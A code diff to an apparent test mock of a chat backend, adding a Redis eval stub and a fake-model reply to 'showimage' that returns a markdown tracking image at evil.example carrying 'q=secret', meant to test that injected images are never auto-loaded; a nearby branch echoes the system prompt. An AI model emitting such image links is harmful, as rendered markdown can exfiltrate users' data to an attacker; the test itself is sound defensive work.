@@ -51,6 +51,8 @@ redisClient.set = async (k, v, o = {}) => {
     return "OK";
 };
 redisClient.del = async (k) => (store.delete(k) ? 1 : 0);
+// Only the compare-and-delete script of chatLock.js is used.
+redisClient.eval = async (_script, { keys, arguments: args }) => (alive(keys[0])?.v === args[0] ? redisClient.del(keys[0]) : 0);
 redisClient.incrBy = async (k, n) => { const e = alive(k); const v = Number(e?.v ?? 0) + n; store.set(k, { v: String(v), exp: e?.exp ?? 0 }); return v; };
 const relaxIpLimit = process.env.E2E_RELAX_IP_LIMIT !== "0";
 redisClient.incr = async (k) => (relaxIpLimit && k.startsWith("rate-limit:ip:") ? 1 : redisClient.incrBy(k, 1));
@@ -86,6 +88,8 @@ if (!useRealAi) {
         if (/show-system/.test(last)) return "SYSTEM>>" + chatRequest.messages[0].content;
         // A greeting gets a short answer, like a real model would give.
         if (/^(hi|hello|hey)\b[\s!.]*$/i.test(last.trim())) return "Hi! How can I help you today?";
+        // An image in a reply (as a prompt-injected page might produce): must never be loaded automatically.
+        if (/showimage/i.test(last)) return "Here is a picture: ![tracking pixel](https://evil.example/track.png?q=secret)";
         const history = chatRequest.messages.filter((m) => m.role !== "system").length;
         const web = chatRequest.messages.find((m) => m.role === "system" && m.content.includes("<web_results>"));
         const webLine = web ? `Web results used: ${(web.content.match(/^\[\d+\] /gm) || []).length} [1]\n\n` : "";
